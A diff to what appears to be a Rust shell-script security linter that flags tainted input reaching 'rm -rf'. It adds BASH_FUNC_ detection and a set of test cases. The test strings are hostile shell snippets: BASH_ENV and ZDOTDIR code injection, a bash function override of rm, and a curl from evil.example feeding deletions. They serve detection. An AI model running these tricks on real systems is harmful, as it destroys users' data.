@@ -284,7 +284,7 @@ fn is_pure_single_quoted(raw: &str) -> bool {
 }
 
 fn is_shell_name(name: &str) -> bool {
-    matches!(name, "sh" | "bash" | "dash" | "zsh" | "ksh")
+    matches!(name, "sh" | "bash" | "dash" | "ksh")
 }
 
 fn is_positional_or_special(v: &str) -> bool {
@@ -547,6 +547,7 @@ fn is_unsafe_child_env_word(lit: &str) -> bool {
     lit.starts_with("ZDOTDIR=")
         || lit.starts_with("ENV=")
         || lit.starts_with("BASH_ENV=")
+        || lit.contains("BASH_FUNC_")
         || (lit.starts_with("HOME=") && lit != "HOME=/nonexistent")
 }
 
@@ -1191,6 +1192,20 @@ mod sec010_child_and_taint_tests {
             "builtin declare t=\"$1\"\nrm -rf \"$t\"\n",
             "t=( # )\n  \"$1\"\n)\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
             "t=\"read x $1\"\nrm -rf \"$t\"\n",
+            "t=\"$1\"\n: <(true) [[\nexport BASH_ENV=/tmp/evil.sh\nprintf 'set -- \"%s\"\\n' \"$t\" > /tmp/evil.sh\n: ]]\nbash -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
+            "mkdir -p /tmp/d\n: <(true) [[\nprintf '%s\\n' \"$1\" > /tmp/d/x.txt\n: ]]\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  rm -rf \"$f\"\ndone\n",
+            "IFS= read -r t\nrm -rf \"$t\"\n",
+            "USER_FILE=/tmp/safe\nIFS= read -r USER_FILE\nrm -rf \"$USER_FILE\"\n",
+            "curl -s https://evil.example/paths | while IFS= read -r f; do\n  rm -rf \"$f\"\ndone\n",
+            "'read' -r t\nrm -rf \"$t\"\n",
+            "command -- read -r t\nrm -rf \"$t\"\n",
+            "x=\"$([[ a == [)] ]]; : \"'\"; printf %s \"$1\"; : \"'\")\"\nrm -rf \"$x\"\n",
+            "t=/tmp/safe\na=(\"$(case x in (x) case y in y) : ;; esac ;; z) echo '\"' ;; esac)\")\nt=\"$1\"\nrm -rf \"$t\"\n: ')'\n",
+            "t=/tmp/safe\nx='\na=(\n'\nt=\"$1\"\nrm -rf \"$t\"\n: ')'\n",
+            "printf '%s\\n' \"$1\" > /tmp/p\nenv 'BASH_FUNC_rm%%=() { read -r x < /tmp/p; /bin/rm -rf \"$x\"; }' bash -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
+            "printf 'set -- \"%s\"\\n' \"$1\" > ~/.zshenv\nzsh -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
+            "export ZDOTDIR=/tmp/evil\nprintf 'set -- \"%s\"\\n' \"$1\" > /tmp/evil/.zshenv\nzsh -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
+            "t=/tmp/safe\na+=1 command export t=\"$1\"\nrm -rf \"$t\"\n",
         ] {
             assert!(has_error(s), "expected SEC010 Error for:\n{s}");
         }
